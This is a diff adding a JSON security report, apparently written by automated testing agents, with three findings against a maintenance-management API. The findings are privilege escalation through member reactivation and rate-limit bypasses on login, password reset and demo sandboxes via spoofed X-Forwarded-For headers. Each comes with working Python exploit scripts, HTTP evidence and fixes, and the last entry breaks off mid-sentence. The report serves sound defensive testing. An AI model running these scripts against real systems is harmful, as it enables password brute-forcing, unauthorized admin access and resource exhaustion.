@@ -1,0 +1,399 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "Privilege escalation: member reactivation restores roles the caller cannot grant",
+    "severity": "medium",
+    "timestamp": "2026-12-07 06:18:50 UTC",
+    "description": "The membership reactivation endpoint restores a suspended member's previously held roles without verifying that the caller holds the permissions those roles carry. A delegated roster manager — a member granted only `member.manage` — can therefore reactivate a suspended administrator and hand back full tenant administration, an appointment the same caller is explicitly refused through the approval, invitation and role-replacement endpoints.",
+    "impact": "A member with delegated roster management — a role created specifically so that non-administrators can administer membership without being given tenant-wide authority — can restore a suspended account's full role set. In the reproduction the restored account immediately held `org_admin` and successfully changed tenant settings and read the tenant's invoice and member rosters, while the account that restored it was refused those same operations. The documented purpose of the grant check is to stop exactly this: \"Without it a delegated roster manager could promote themselves through a second account.\" Practical exploitation needs a suspended account that still carries the higher roles, which is the normal result of suspending (rather than removing) a member — for example an administrator suspended after a dispute, or an attacker's own second account that was given admin earlier and then suspended. Repeated use converts a bounded roster-management delegation into durable tenant-administrator access, exposing and allowing modification of all tenant data (properties, requests, work orders, invoices, members, roles, settings).",
+    "target": "http://host.docker.internal:4000",
+    "technical_analysis": "FixFlow treats appointment as a grant: `MembershipService.assertAppointmentAllowed` (memberships/service.ts:1188) refuses when a role carries a permission the actor does not hold, and its own comment states the escalation it prevents — \"without it a delegated roster manager could promote themselves through a second account\". Three paths call it: `approve` (service.ts:548), `createInvitation`, and `replaceRoles` (service.ts:823). `reactivate` (service.ts:921) does not.\n\nThe route itself carries no permission middleware (memberships/routes.ts:151); authorization comes from `requireManage` (service.ts:926), which requires only `member.manage`. Suspension deliberately keeps the member's `member_roles` rows so a later reactivation restores the person exactly as they were, and `remove` is the path that deletes them (service.ts:714). Reactivation therefore reinstates whatever grants the row still holds: the transaction at service.ts:953 only checks that at least one `member_roles` row exists (`if (!held) throw ILLEGAL_TRANSITION`) and then updates `organization_members.status` to `active`. The returned `TenantContext` from `requireManage` — which already carries the actor's permission set — is discarded, so the role set being restored is never compared against it.\n\nConsequently the set of permissions a caller may hand out is uncapped on this one path. A member whose only grant is `member.manage` can reactivate a suspended membership that retains `org_admin` (21 permissions), restoring tenant-wide administration it was explicitly refused permission to appoint through `approve` or `PUT .../roles`. Because suspension destroys existing sessions but not the credential, the restored person simply logs in again and acts with full administrative authority.",
+    "poc_description": "1. Register a fresh account, log in, and create an organization with `POST /api/v1/organizations`; the caller becomes `org_admin` of that organization.\n2. Register three more accounts (delegated manager, target, probe) and log each one in.\n3. As the organization's `org_admin`, create a custom role carrying only `member.manage` via `POST /organizations/{orgId}/roles`.\n4. Have the target and probe accounts submit `POST /memberships/join {organizationId}`, then approve the target into the organization's `org_admin` role (`POST .../members/{id}/approve {\"roleId\": org_admin}`) and the delegated manager into the custom `member.manage`-only role.\n5. Verify the control: as the delegated manager, call `POST .../members/{probeMembershipId}/approve {\"roleId\": org_admin}` — the API refuses with `403 PERMISSION_NOT_HELD`, listing the permissions the manager does not hold.\n6. As the organization's `org_admin`, suspend the target member (`POST .../members/{targetMembershipId}/suspend`, returns `{\"status\":\"suspended\"}`).\n7. As the delegated manager, call `POST .../members/{targetMembershipId}/reactivate` — the API answers `200 {\"status\":\"active\"}` even though the manager cannot grant the roles that membership retains.\n8. Log in as the restored account and confirm the authority it regained: `PATCH /organizations/{orgId}/settings`, `GET /organizations/{orgId}/invoices` and `GET /organizations/{orgId}/members` all return `200`, while the same requests made with the delegated manager's session return `403`.",
+    "poc_script_code": "```python\nimport time, requests\n\nAPI = \"http://host.docker.internal:4000\"\nPW = \"MaProbe!2026x\"\nTS = int(time.time())\n\ndef new(payload):\n    s = requests.Session()\n    r = s.post(f\"{API}/api/v1/auth/register\", json=payload)\n    s.post(f\"{API}/api/v1/auth/login\", json={\"email\": payload[\"email\"], \"password\": PW})\n    return s, r.json()[\"userId\"]\n\nlab, _ = new({\"name\": \"lab\", \"email\": f\"lab-{TS}@example.test\", \"password\": PW})\nadmin = lab.post(f\"{API}/api/v1/organizations\",\n                 json={\"name\": \"Lab\", \"slug\": f\"lab-{TS}\", \"timezone\": \"Africa/Cairo\"}).json()\nORG, ADMIN_ROLE = admin[\"organization\"][\"id\"], admin[\"roleId\"]\n\nroster, roster_uid = new({\"name\": \"roster\", \"email\": f\"roster-{TS}@example.test\", \"password\": PW})\ntarget, target_uid = new({\"name\": \"target\", \"email\": f\"target-{TS}@example.test\", \"password\": PW})\nprobe, probe_uid = new({\"name\": \"probe\", \"email\": f\"probe-{TS}@example.test\", \"password\": PW})\n\n# a delegated role that can manage the roster but nothing else\nROSTER_ROLE = lab.post(f\"{API}/api/v1/organizations/{ORG}/roles\",\n                       json={\"name\": \"Roster Manager\",\n                             \"grants\": [{\"permission\": \"member.manage\", \"effect\": \"allow\"}]}\n                       ).json()[\"role\"][\"id\"]\n\ndef join(s):  s.post(f\"{API}/api/v1/memberships/join\", json={\"organizationId\": ORG})\ndef members(): return lab.get(f\"{API}/api/v1/organizations/{ORG}/members\").json()[\"members\"]\ndef mid(uid): return next(m[\"membershipId\"] for m in members() if m[\"userId\"] == uid)\n\nfor s in (roster, target, probe): join(s)\nlab.post(f\"{API}/api/v1/organizations/{ORG}/members/{mid(roster_uid)}/approve\",\n         json={\"roleId\": ROSTER_ROLE})\nlab.post(f\"{API}/api/v1/organizations/{ORG}/members/{mid(target_uid)}/approve\",\n         json={\"roleId\": ADMIN_ROLE})\n\n# control: appointment is a grant, so the delegated manager is refused\nr = roster.post(f\"{API}/api/v1/organizations/{ORG}/members/{mid(probe_uid)}/approve\",\n                json={\"roleId\": ADMIN_ROLE})\nassert r.status_code == 403 and r.json()[\"error\"][\"code\"] == \"PERMISSION_NOT_HELD\", r.text\n\n# a member (not the caller) is suspended; suspension keeps the grants\nlab.post(f\"{API}/api/v1/organizations/{ORG}/members/{mid(target_uid)}/suspend\")\nassert roster.get(f\"{API}/api/v1/organizations/{ORG}/settings\").status_code == 403\n\n# exploit: the same caller restores the admin it cannot appoint\nr = roster.post(f\"{API}/api/v1/organizations/{ORG}/members/{mid(target_uid)}/reactivate\")\nassert r.status_code == 200 and r.json()[\"status\"] == \"active\", r.text\n\ns = requests.Session()\ns.post(f\"{API}/api/v1/auth/login\", json={\"email\": f\"target-{TS}@example.test\", \"password\": PW})\nprint(\"restored admin PATCH settings:\", s.patch(f\"{API}/api/v1/organizations/{ORG}/settings\",\n      json={\"maxOpenWorkOrdersPerTechnician\": 11}).status_code)   # 200\nprint(\"restored admin GET invoices:  \", s.get(f\"{API}/api/v1/organizations/{ORG}/invoices\").status_code)  # 200\nprint(\"reactivating manager settings:\", roster.patch(f\"{API}/api/v1/organizations/{ORG}/settings\",\n      json={\"maxOpenWorkOrdersPerTechnician\": 12}).status_code)   # 403\n```",
+    "remediation_steps": "Apply the same grant-authority rule that `approve`, invitation creation and role replacement already enforce to the reactivation path: before flipping a suspended membership back to `active`, load every role the membership still holds and refuse with `403 PERMISSION_NOT_HELD` when any of those roles grants a permission the calling member does not itself hold. The caller's effective permission set is already computed by the `requireManage` check at the top of the method and is simply discarded today; passing it into the same helper used by the other three appointment paths keeps one definition of \"appointing is a grant\" instead of adding a fourth. Alternatively, restrict reactivation to members whose retained roles the caller can grant, and require a full re-approval (with an explicit role choice) when the retained set exceeds the caller's authority. Also decide and document the tenant-administrator case explicitly: restoring an `org_admin` is an appointment to `org_admin` and should be allowed only for a caller who holds the administrative permission set. Existing safeguards that must be preserved: the single-membership check, the \"membership that lost its roles cannot be reactivated\" rule, last-administrator protection on suspend/removal, and immediate session destruction on suspension. A regression test should cover a `member.manage`-only caller reactivating a suspended `org_admin` and expect `403 PERMISSION_NOT_HELD`.",
+    "evidence": "Control — the delegated roster manager is refused when it tries to *appoint* the same role through the approval endpoint:\n\n```http\nPOST /api/v1/organizations/{orgId}/members/{probeMembershipId}/approve\n{\"roleId\": \"{org_admin_role_id}\"}\n\nHTTP/1.1 403 Forbidden\n{\"error\":{\"code\":\"PERMISSION_NOT_HELD\",\"message\":\"لا يمكنك تعيين دور يمنح صلاحية لا تملكها أنت.\",\"details\":[{\"path\":\"roleId\",\"message\":\"request.create\"},{\"path\":\"roleId\",\"message\":\"request.create_on_behalf\"},{\"path\":\"roleId\",\"message\":\"request.assign\"}, \"... 21 permissions ...\"]}}\n```\n\nExploit — the same caller reactivates a suspended `org_admin` member:\n\n```http\nPOST /api/v1/organizations/{orgId}/members/{targetMembershipId}/reactivate\nCookie: ff_session=<delegated roster manager session>\n\nHTTP/1.1 200 OK\n{\"status\":\"active\"}\n```\n\nResult — the restored account holds `org_admin` again, while the reactivating account does not:\n\n```http\nPUT/PATCH /api/v1/organizations/{orgId}/settings          (restored account)  -> 200 {\"maxOpenWorkOrdersPerTechnician\": 11}\nGET /api/v1/organizations/{orgId}/invoices                (restored account)  -> 200 {\"data\":[]}\nGET /api/v1/organizations/{orgId}/members                 (restored account)  -> 200 {\"members\":[ ... ]}\nPATCH /api/v1/organizations/{orgId}/settings              (reactivating account) -> 403 FORBIDDEN\nGET /api/v1/organizations/{orgId}/invoices                (reactivating account) -> 403 FORBIDDEN\nGET /api/v1/organizations/{orgId}/roles                   (reactivating account) -> 403 FORBIDDEN\n```",
+    "assumptions": "Requires an authenticated member who holds `member.manage` but not the full `org_admin` permission set (a delegated roster manager), which exists only when the tenant has defined a custom role carrying `member.manage`. Also requires a suspended member whose retained roles carry permissions that delegated manager does not hold. Demo seed data ships no such limited role (in the seeded tenants only `org_admin` holds `member.manage`), so the configuration was created in a dedicated test organization to demonstrate the gap.",
+    "counterevidence": "The strongest case against: retaining grants across a suspension is documented, intended behaviour (\"a reactivated member comes back exactly as they were\"), and only a role carrying `member.manage` can reach the route, so the window is limited to tenants that delegate roster management. Checked and rejected: (a) the reactivating account does not hold the permissions it restores — verified by its own 403 on `PATCH /settings`, `GET /invoices` and `GET /roles` at the same time as its successful reactivation; (b) reactivation is not a self-service path — `POST /memberships/join` refuses to flip a suspended row back to active and `reactivate` requires `member.manage`; (c) the same grant rule is enforced on every sibling appointment path (`approve`, `invitations`, `PUT .../roles`), which shows the control exists and this path skips it rather than that the rule does not apply; (d) the restored account can log in again after suspension (sessions are destroyed, the password still works), so the restored authority is usable. No other guard (last-admin check, single-membership rule) covers the grant-authority question.",
+    "confidence": "high",
+    "confidence_rationale": "Full end-to-end reproduction against the running API with fresh test accounts: a member holding only `member.manage` was refused when appointing that role through `POST .../approve` (403 PERMISSION_NOT_HELD) but succeeded through `POST .../reactivate` (200), after which the restored account exercised `organization.manage` and `invoice.manage` (PATCH settings 200, GET invoices 200) while the reactivating account was still refused those same calls (403).",
+    "severity_change_conditions": "Evidence that tenants commonly (or by default) delegate `member.manage` through custom roles while administrators are suspended rather than removed would remove the environmental precondition, move the vector to `AC:L` and raise this to High (8.1). Conversely, if no deployed tenant defines a role that carries `member.manage` without the administrative permission set, no account exists that can reach this path and the issue is a latent authorization gap with no reachable attacker.",
+    "fix_effort": "low",
+    "cvss": 6.8,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "H",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "H",
+      "availability": "N"
+    },
+    "endpoint": "POST /api/v1/organizations/{organizationId}/members/{membershipId}/reactivate",
+    "method": "POST",
+    "cwe": "CWE-269",
+    "finding_class": "dynamic",
+    "agent_id": "5ef4a338",
+    "agent_name": "Mass Assignment & Data Exposure",
+    "http_exchange_ids": [
+      "3334",
+      "3332",
+      "3328",
+      "3429",
+      "3433"
+    ],
+    "update_history": [
+      {
+        "timestamp": "2026-12-07 06:19:14 UTC",
+        "fields": [
+          "http_exchange_ids"
+        ],
+        "reason": "Attaching the captured HTTP exchanges that prove the finding: the successful reactivation by the delegated manager, the refused appointment of the same role (control), the baseline approval, and the restored account's successful admin call next to the reactivating account's refusal.",
+        "agent_id": "5ef4a338",
+        "agent_name": "Mass Assignment & Data Exposure"
+      }
+    ],
+    "updated_at": "2026-12-07 06:19:14 UTC"
+  },
+  {
+    "id": "vuln-0002",
+    "title": "Login, registration and password-reset rate limits bypassable with a spoofed X-Forwarded-For header",
+    "severity": "medium",
+    "timestamp": "2026-12-07 06:41:10 UTC",
+    "description": "The API throttles authentication attempts, account registration and password-reset requests by a key built from `req.ip` plus the address, but `req.ip` is taken from the client-supplied `X-Forwarded-For` header because `app.set('trust proxy', …)` is enabled while nothing on the request path overwrites that header. Sending a different `X-Forwarded-For` value on each request therefore gives an attacker a fresh rate-limit bucket per request: the 10-attempts-per-15-minutes login limit, the 5-per-15-minutes password-reset limit and the registration limit never trigger, turning the only anti-automation control on the credential, reset and sign-up surfaces into a no-op. Proven live: the same account answers 429 on the 11th wrong password without the header, and 401 forever when the header is rotated.",
+    "impact": "An unauthenticated attacker can make unlimited password guesses against any account, unlimited password-reset requests for any address (mail flooding of a third party), and unlimited account registrations, all from a single connection. Because the limit is removed rather than weakened, credential-stuffing from breach corpora and slow online guessing against the login endpoint become feasible at the pace the attacker's connection allows; a match yields full account access, which in this product includes tenant data. The demonstrated consequence in this report is the removal of the throttle itself; no credential was actually guessed, so confidentiality/integrity impact is contingent on a weak or reused password matching.",
+    "target": "http://host.docker.internal:4000",
+    "technical_analysis": "Three pieces combine into the defect.\n\n`apps/api/src/app.ts:84-89` enables Express's trust-proxy support whenever the configured hop count is non-zero, and `apps/api/src/server.ts:529` supplies `env.TRUST_PROXY_HOPS`. Once trust proxy is on, Express computes `req.ip` from the `X-Forwarded-For` header rather than from the socket address.\n\nThe auth routes then put `req.ip` into the limiter context: `apps/api/src/modules/auth/routes.ts:74` (`if (req.ip !== undefined) context.ip = req.ip;`) for login and the same expression at line 136 for `forgot-password`. `apps/api/src/modules/auth/service.ts:411` and `:640` consume the limiter with `rateLimitIdentifier(context.ip, email)`, whose body at `apps/api/src/modules/auth/service.ts:1179-1181` is `` `${ip ?? 'unknown-ip'}|${email}` ``. So the bucket name for a login attempt is literally built from a header value the caller chooses.\n\nThe limiter itself is correct — a fixed window of 10 per 15 minutes for login, 5 per 15 minutes for reset (`apps/api/src/server.ts:60-71`, `apps/api/src/lib/rate-limiter.ts`) — and it does fire when the header is absent. What defeats it is that the client can reset the counter by changing the address component of its key on every request. Nothing in the stack sanitises the header: the local development proxy forwards the caller's `X-Forwarded-For` verbatim, and the API accepts whatever it contains as the client address.\n\nThe `request.create` limiter is unaffected because it is keyed on `membershipId` (`apps/api/src/modules/maintenance/service.ts:216`); the demo-sandbox limiter (`apps/api/src/modules/demo/service.ts:77`) is keyed on the same spoofable address and shares the defect.",
+    "poc_description": "1. Register three throwaway accounts so each experiment starts from an empty rate-limit bucket (in this deployment registration is itself throttled, so send a distinct `X-Forwarded-For` per registration).\n2. Baseline, no `X-Forwarded-For`: POST /api/v1/auth/login 11 times with the same account and a wrong password. Attempts 1-10 return 401 `INVALID_CREDENTIALS`; attempt 11 returns 429 `RATE_LIMITED`.\n3. Fixed spoofed address: repeat the same 11 attempts with an identical `X-Forwarded-For: 203.0.113.9`. The same sequence appears (10 x 401, then 429), confirming the bucket is keyed on that header value.\n4. Bypass: repeat the 11 attempts against a fresh account while changing only the header (`X-Forwarded-For: 198.51.100.1` … `198.51.100.11`). Every attempt returns 401 — the limiter never fires.\n5. Same pattern on POST /api/v1/auth/forgot-password: with a fixed `X-Forwarded-For` the 6th request returns 429; with a rotating `X-Forwarded-For` nine consecutive requests all return 202.",
+    "poc_script_code": "```python\nimport secrets, time, requests\n\nAPI = \"http://host.docker.internal:4000/api/v1\"\nPW = \"FixFlow!Demo2026\"\n\ndef reg(tag):\n    email = f\"qa-xff-{tag}-{secrets.token_hex(4)}@example.test\"\n    requests.post(API + \"/auth/register\",\n                  json={\"email\": email, \"password\": PW, \"name\": \"QA\"},\n                  headers={\"X-Forwarded-For\": f\"198.51.100.{secrets.randbelow(200) + 20}\"})\n    return email\n\ndef attempts(email, xff=None, n=11, path=\"/auth/login\", body=None):\n    out = []\n    for i in range(n):\n        headers = {\"X-Forwarded-For\": xff} if xff else {}\n        payload = body or {\"email\": email, \"password\": f\"wrong-password-{i}\"}\n        r = requests.post(API + path, json=payload, headers=headers, timeout=20)\n        out.append(r.status_code)\n        time.sleep(0.4)\n    return out\n\ncontrol = reg(\"ctl\")\nprint(\"no XFF:       \", attempts(control))                      # 401 x10, 429\n\nfixed = reg(\"fixed\")\nprint(\"fixed XFF:    \", attempts(fixed, \"203.0.113.9\"))          # 401 x10, 429\n\nbypass = reg(\"rotate\")\ncodes = []\nfor i in range(11):                                             # change the header each time\n    r = requests.post(API + \"/auth/login\",\n                      json={\"email\": bypass, \"password\": f\"wrong-password-{i}\"},\n                      headers={\"X-Forwarded-For\": f\"198.51.100.{i + 1}\"}, timeout=20)\n    codes.append(r.status_code)\nprint(\"rotating XFF: \", codes)                                  # 401 x11, never 429\n\nreset = reg(\"reset\")\nprint(\"reset fixed:  \", attempts(reset, \"203.0.113.77\", 7, \"/auth/forgot-password\",\n                                {\"email\": reset}))              # 202 x5, 429\nprint(\"reset rotate: \", [requests.post(API + \"/auth/forgot-password\",\n                                       json={\"email\": reset},\n                                       headers={\"X-Forwarded-For\": f\"198.51.100.{30 + i}\"}\n                                       ).status_code for i in range(9)])  # 202 x9\n```",
+    "remediation_steps": "Build the rate-limit key from an address the caller cannot set. Either key on the transport peer (`req.socket.remoteAddress`) for every limiter that today uses `req.ip`, or derive the client address from a header only when the request demonstrably arrived through the trusted proxy (for example by requiring a shared proxy secret and having the proxy overwrite, not append, `X-Forwarded-For`).\n\nIn addition, keep `TRUST_PROXY_HOPS` at the exact number of proxies that front the API and verify the outermost proxy replaces the client-supplied header; a trust-proxy setting without a sanitising proxy is the same as trusting the client.\n\nApply the same change to the login, password-reset, registration and demo-sandbox limiters, and add a regression test that sends a rotating `X-Forwarded-For` while asserting the limiter still refuses the 11th attempt.",
+    "evidence": "All requests were sent from one TCP connection to `host.docker.internal:4000`; only the `X-Forwarded-For` header differs.\n\nBaseline, same account, no `X-Forwarded-For` — the limiter works (10 attempts then 429):\n\n```http\nPOST /api/v1/auth/login HTTP/1.1\nContent-Type: application/json\n\n{\"email\":\"qa-xff2-ctl-ff9234b5@example.test\",\"password\":\"wrong-password-0\"}\nHTTP/1.1 401 Unauthorized\n{\"error\":{\"code\":\"INVALID_CREDENTIALS\",\"message\":\"البريد الإلكتروني أو كلمة المرور غير صحيحة.\"}}\n...\nHTTP/1.1 429 Too Many Requests\n{\"error\":{\"code\":\"RATE_LIMITED\",\"message\":\"محاولات كثيرة جدًا. انتظر قليلاً ثم حاول مرة أخرى.\"}}\n```\n\nBypass, same account, `X-Forwarded-For` changed on every attempt — no 429 ever:\n\n```http\nPOST /api/v1/auth/login HTTP/1.1\nContent-Type: application/json\nX-Forwarded-For: 198.51.100.1\n\n{\"email\":\"qa-xff2-rot-01483df3@example.test\",\"password\":\"wrong-password-0\"}\nHTTP/1.1 401 Unauthorized\n\nPOST /api/v1/auth/login HTTP/1.1\nX-Forwarded-For: 198.51.100.11\n\n{\"email\":\"qa-xff2-rot-01483df3@example.test\",\"password\":\"wrong-password-10\"}\nHTTP/1.1 401 Unauthorized\n```\n\nAttempt 11 with a fixed `X-Forwarded-For: 203.0.113.9` on a third account again answers `429`, which shows the bucket is derived from the header value and not from the connection.\n\nPassword-reset limiter, identical pattern:\n\n```http\nPOST /api/v1/auth/forgot-password  X-Forwarded-For: 203.0.113.77   -> 202, 202, 202, 202, 202, 429, 429\nPOST /api/v1/auth/forgot-password  (header rotated 198.51.100.30..38) -> 202 x9\n```\n\nRegistration is throttled in this deployment with a one-hour window (`Retry-After: 3349` on a fixed address) and is likewise unlimited when the header is rotated: three consecutive registrations with distinct `X-Forwarded-For` values all returned `201`.",
+    "assumptions": "The deployment reaches the API through a hop that does not overwrite `X-Forwarded-For` (observed: the value sent by the client reaches the application unchanged and Express trusts it). The attacker needs no credentials and no user interaction; only a network path to `/api/v1/auth/*`. A successful guess additionally requires the victim to have a weak or reused password, which the password policy makes harder but does not prevent for reused credentials.",
+    "counterevidence": "The limiter is genuinely present and functional: with no `X-Forwarded-For` (or a constant one) the 11th login and the 6th reset request are refused with 429 and a `Retry-After`, so this is not a missing control but a spoofable key. I checked for compensating controls on the same path: no account lockout exists by design (`apps/api/src/lib/rate-limiter.ts` documents that lockout would be a DoS tool), no CAPTCHA, no per-address global cap, and no WAF or gateway in front of the API that normalises the header (the API answers directly, with its own error envelope). Password policy (>=10 characters, common-password and email denylist, Argon2id) raises the cost of guessing and is the main reason this is not rated higher; it does not stop credential stuffing with a reused password. No password was actually guessed during this test, so account takeover is the realistic consequence, not a demonstrated step.",
+    "confidence": "high",
+    "confidence_rationale": "Live, repeatable proof on the running API: three accounts, three header conditions, consistent results (429 with a constant or absent header, 401 for every rotated-header attempt).",
+    "severity_change_conditions": "A successful login obtained by guessing a credential through this bypass (or confirmation that the deployed reverse proxy does not sanitise X-Forwarded-For in production as well) would raise this to High; a deployment where the fronting proxy overwrites the header and TRUST_PROXY_HOPS matches the real hop count would reduce it to a configuration finding.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "L",
+      "integrity": "L",
+      "availability": "N"
+    },
+    "endpoint": "/api/v1/auth/login",
+    "method": "POST",
+    "cwe": "CWE-307",
+    "code_locations": [
+      {
+        "file": "apps/api/src/app.ts",
+        "start_line": 84,
+        "end_line": 89,
+        "snippet": "  if (trustProxy > 0) {\n    // The hop count, not `1` and not `true`: `app.set('trust proxy', 1)` would\n    // still trust the leftmost client-supplied header when two proxies are in\n    // front, and `true` trusts all of them.\n    app.set('trust proxy', trustProxy);\n  }",
+        "label": "Trust-proxy is enabled from configuration, making req.ip header-derived"
+      },
+      {
+        "file": "apps/api/src/config/env.ts",
+        "start_line": 87,
+        "end_line": 87,
+        "snippet": "    TRUST_PROXY_HOPS: z.coerce.number().int().min(0).max(10).default(0),",
+        "label": "Hop count comes from the environment and is non-zero in this deployment"
+      },
+      {
+        "file": "apps/api/src/server.ts",
+        "start_line": 529,
+        "end_line": 529,
+        "snippet": "    trustProxy: env.TRUST_PROXY_HOPS,",
+        "label": "Wiring of the hop count into the app"
+      },
+      {
+        "file": "apps/api/src/modules/auth/routes.ts",
+        "start_line": 74,
+        "end_line": 74,
+        "snippet": "      if (req.ip !== undefined) context.ip = req.ip;",
+        "label": "Login limiter context takes the caller-controlled req.ip"
+      },
+      {
+        "file": "apps/api/src/modules/auth/routes.ts",
+        "start_line": 136,
+        "end_line": 136,
+        "snippet": "      if (req.ip !== undefined) context.ip = req.ip;",
+        "label": "Password-reset limiter context does the same"
+      },
+      {
+        "file": "apps/api/src/modules/auth/service.ts",
+        "start_line": 1179,
+        "end_line": 1181,
+        "snippet": "function rateLimitIdentifier(ip: string | undefined, email: string): string {\n  return `${ip ?? 'unknown-ip'}|${email}`;\n}",
+        "label": "The key that is actually consumed: ip|email"
+      },
+      {
+        "file": "apps/api/src/modules/auth/service.ts",
+        "start_line": 411,
+        "end_line": 411,
+        "snippet": "      await this.loginLimiter.consume(rateLimitIdentifier(context.ip, email));",
+        "label": "Login consumes the spoofable key"
+      },
+      {
+        "file": "apps/api/src/modules/auth/service.ts",
+        "start_line": 640,
+        "end_line": 640,
+        "snippet": "      await this.resetLimiter.consume(rateLimitIdentifier(context.ip, email));",
+        "label": "Password reset consumes the spoofable key"
+      }
+    ],
+    "http_exchange_ids": [
+      "4905",
+      "4938",
+      "4949",
+      "4982",
+      "5111",
+      "5146",
+      "5243"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "47c18107",
+    "agent_name": "Session & Auth Flaws"
+  },
+  {
+    "id": "vuln-0003",
+    "title": "Anonymous demo-sandbox rate limit bypassed with a client-controlled X-Forwarded-For header",
+    "severity": "medium",
+    "timestamp": "2026-12-07 06:47:06 UTC",
+    "description": "The public `POST /api/v1/demo/sandbox` endpoint provisions a complete tenant for anyone who asks. Its only anti-automation control is a per-address budget of three sandboxes per hour, and that budget is keyed on the request's source address as reported by the `X-Forwarded-For` header. A caller that can reach the API directly sets an arbitrary address in that header and receives a fresh three-request budget for every invented value, converting a 3-per-hour cap into an unlimited anonymous tenant-creation primitive.",
+    "impact": "An unauthenticated attacker can create demo tenants without limit. Each created sandbox costs a memory-hard password hash and roughly thirty rows across users, organizations, the public organization directory, roles, role permissions, memberships, categories, properties, buildings, units and SLA policies, and each one is a working login that survives for the sandbox lifetime. Repeated calls therefore work as a cheap resource-exhaustion primitive against the API and its database, and every created tenant is published in the anonymous organization directory, so the directory can be filled with attacker-chosen entries. No other tenant's data is readable or modifiable through this route.",
+    "target": "http://host.docker.internal:4000",
+    "technical_analysis": "The demo router has no session guard by design and hands the caller's address to the service:\n\n```typescript title=apps/api/src/modules/demo/routes.ts startLineNumber=40 endLineNumber=48\nrouter.post('/sandbox', async (req, res) => {\n  // The address is the only identity available. Behind a proxy it is the real\n  // client's because `TRUST_PROXY_HOPS` tells Express how many hops to believe.\n  const sandbox = await service.create(req.ip ?? 'unknown');\n  ...\n});\n```\n\n`SandboxService.create` then uses that value as the sole rate-limit key:\n\n```typescript title=apps/api/src/modules/demo/service.ts startLineNumber=70 endLineNumber=79\nasync create(attemptKey: string): Promise<SandboxCredentials> {\n  ...\n  if (this.limiter !== undefined) {\n    await this.limiter.consume(`sandbox-create|${attemptKey}`);\n  }\n```\n\nThe limiter itself is correct (a fixed window of 3 attempts per hour, `apps/api/src/server.ts:92`); the weakness is the identity it is keyed on. `req.ip` is derived from `X-Forwarded-For` whenever Express has a non-zero `trust proxy` hop count (`apps/api/src/app.ts:84-88`), and this deployment runs with a hop count of at least one. Because the API port is reachable directly, the only \"hop\" in front of it is whatever the caller says it is, so `req.ip` becomes fully caller-controlled:\n\n```bash\ncurl -X POST http://host.docker.internal:4000/api/v1/demo/sandbox \\\n  -H 'Content-Type: application/json' -H 'X-Forwarded-For: 198.51.100.7' -d '{}'\n```\n\nThe deployment's own configuration notes state the hazard precisely — `TRUST_PROXY_HOPS` \"is what lets a client reset its own rate-limit bucket by inventing an address\" — and the running stack is evidently configured for one hop (a proxy in front of the API), which is exactly the case where a directly reachable client can spoof the header. Only `X-Forwarded-For` is honoured; an equivalent `Forwarded: for=...` header does not reset the bucket, which confirms the metric comes from Express's own proxy handling rather than from something the route reads explicitly.",
+    "poc_description": "1. Send `POST /api/v1/demo/sandbox` with no forwarding header until the shared address budget is spent; the third such request answers `429 RATE_LIMITED`.\n2. Send the same request again with an arbitrary `X-Forwarded-For` address; it answers `201` and returns a new tenant id, login address and password.\n3. Repeat step 2 with the same spoofed address to consume the new key's budget, then with a different address to obtain another fresh budget.",
+    "poc_script_code": "```python\nimport requests, random\n\nURL = \"http://host.docker.internal:4000/api/v1/demo/sandbox\"\n\ndef create(xff=None):\n    headers = {\"Content-Type\": \"application/json\"}\n    if xff:\n        headers[\"X-Forwarded-For\"] = xff\n    return requests.post(URL, headers=headers, data=\"{}\", timeout=30)\n\n# 1. baseline: the honest source address is exhausted after three sandboxes\nfor _ in range(4):\n    r = create()\n    print(\"no spoof:\", r.status_code, r.text[:120])\n    if r.status_code == 429:\n        break\n\n# 2. bypass: every invented address starts a new three-request budget\nfor _ in range(6):\n    spoofed = \"203.0.113.\" + str(random.randint(1, 254))\n    r = create(spoofed)\n    print(\"spoofed\", spoofed, \"->\", r.status_code, r.text[:160])\n```",
+    "remediation_steps": "Key the sandbox budget on an address the caller cannot choose. The smallest fix is to stop deriving the limiter key from `req.ip` on this route and use the socket peer address (`req.socket.remoteAddress`) for the per-address budget, so a forwarded header can never reset it; keep the existing hop-count configuration for everything that legitimately needs the real client address. Where the API is meant to sit behind a proxy, also restrict the exposure — bind the API to the proxy's interface so that direct connections are impossible. If a public demo must stay reachable from anywhere, add a second control that does not depend on addresses at all, such as a global per-window cap on sandbox creation across the deployment, and have the worker sweep the sandbox tenants often enough that the created set stays bounded. Rotating the address component per attempt without any global ceiling leaves the resource-exhaustion path open.",
+    "evidence": "The shared source address is exhausted and the endpoint refuses further callers — the control does work when the header is absent:\n\n```http\nPOST /api/v1/demo/sandbox HTTP/1.1\nHost: host.docker.internal:4000\nContent-Type: application/json\nContent-Length: 2\n\n{}\n```\n\n```http\nHTTP/1.1 429 Too Many Requests\nRetry-After: 3553\nContent-Type: application/json\n\n{\"error\":{\"code\":\"RATE_LIMITED\",\"message\":\"محاولات كثيرة جدًا. انتظر قليلًا ثم حاول مرة أخرى.\",\"requestId\":\"b9213064-52de-4a34-9f28-d87c140d7a60\"}}\n```\n\nTwo requests with a spoofed address minted two new tenants immediately after that refusal:\n\n```http\nPOST /api/v1/demo/sandbox HTTP/1.1\nHost: host.docker.internal:4000\nX-Forwarded-For: 198.51.100.7\nContent-Type: application/json\n\n{}\n```\n\n```http\nHTTP/1.1 201 Created\nCache-Control: no-store\n\n{\"sandbox\":{\"tenantId\":\"01a24f1e-0e5e-76d2-8312-a6f81c6b91ca\",\"organizationName\":\"مساحة تجريبية\",\"organizationSlug\":\"sandbox-f81c6b91ca\",\"email\":\"visitor-f81c6b91ca@sandbox.demo\",\"password\":\"…\",\"expiresAt\":\"2026-12-07T12:08:19.550Z\",\"requestQuota\":25}}\n```\n\n```http\nHTTP/1.1 201 Created\n{\"sandbox\":{\"tenantId\":\"01a24f1e-185f-72d8-af30-4e5da7a06e19\",\"organizationSlug\":\"sandbox-5da7a06e19\",\"email\":\"visitor-5da7a06e19@sandbox.demo\",\"expiresAt\":\"2026-12-07T12:08:22.111Z\",\"requestQuota\":25}}\n```\n\nA control header that is not part of 